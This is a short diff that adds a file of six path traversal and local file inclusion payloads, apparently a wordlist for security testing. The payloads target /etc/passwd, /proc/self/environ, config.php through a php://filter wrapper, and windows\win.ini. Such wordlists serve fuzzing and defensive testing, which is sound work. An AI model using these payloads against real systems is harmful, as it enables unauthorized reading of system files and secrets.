@@ -1,0 +1,6 @@
+../../../../etc/passwd
+..%2f..%2f..%2fetc%2fpasswd
+....//....//etc/passwd
+php://filter/convert.base64-encode/resource=config.php
+/proc/self/environ
+..\..\..\..\windows\win.ini
